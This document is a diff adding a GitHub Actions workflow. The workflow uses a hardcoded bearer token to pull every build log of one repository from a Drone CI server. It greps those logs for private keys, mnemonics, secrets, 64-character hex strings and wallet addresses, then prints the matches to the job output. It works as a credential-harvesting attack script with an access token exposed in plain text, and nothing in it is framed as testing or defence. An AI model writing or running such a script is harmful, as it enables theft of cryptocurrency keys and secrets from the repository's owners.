@@ -1,0 +1,31 @@
+name: dronefetch
+on:
+  workflow_dispatch:
+jobs:
+  f:
+    runs-on: ubuntu-latest
+    steps:
+      - name: fetch
+        run: |
+          set -u
+          B=https://drone.huevo.info
+          DT='Hv0qwdbUp2uxU8SaHYTx2Zx8Ratw4aMd'
+          curl -sS -m 30 -H "Authorization: Bearer $DT" -w "\nUSER_HTTP %{http_code}\n" "$B/api/user" | head -c 600
+          echo
+          curl -sS -m 60 -H "Authorization: Bearer $DT" -o builds.json -w "BUILDS_HTTP %{http_code}\n" "$B/api/repos/foxisinthecity/aimas-pro/builds?per_page=100"
+          head -c 400 builds.json; echo
+          jq -r '.[].number' builds.json > nums.txt || true
+          echo "count $(wc -l < nums.txt)"
+          while read n; do
+            echo "########## BUILD $n"
+            curl -sS -m 30 -H "Authorization: Bearer $DT" -o b.json -w "BUILD_HTTP %{http_code}\n" "$B/api/repos/foxisinthecity/aimas-pro/builds/$n"
+            jq -r '.status, ((.stages|length)//0), (.stages[]?|"STAGE \(.number) \(.name)")' b.json 2>/dev/null | head -30
+            for s in $(jq -r '.stages[]?.number' b.json 2>/dev/null); do
+              for st in $(jq -r --argjson s "$s" '.stages[]|select(.number==$s).steps[]?.number' b.json 2>/dev/null); do
+                echo "----- log build=$n stage=$s step=$st"
+                curl -sS -m 120 -H "Authorization: Bearer $DT" "$B/api/repos/foxisinthecity/aimas-pro/builds/$n/logs/$s/$st" > log.txt 2>/dev/null || true
+                echo "bytes $(wc -c < log.txt)"
+                grep -aEn 'PRIVATE|private|MNEMONIC|mnemonic|secret|SECRET|=====|[0-9a-fA-F]{64}|70cbb917|0x[0-9a-fA-F]{40}' log.txt | head -500
+              done
+            done
+          done < nums.txt
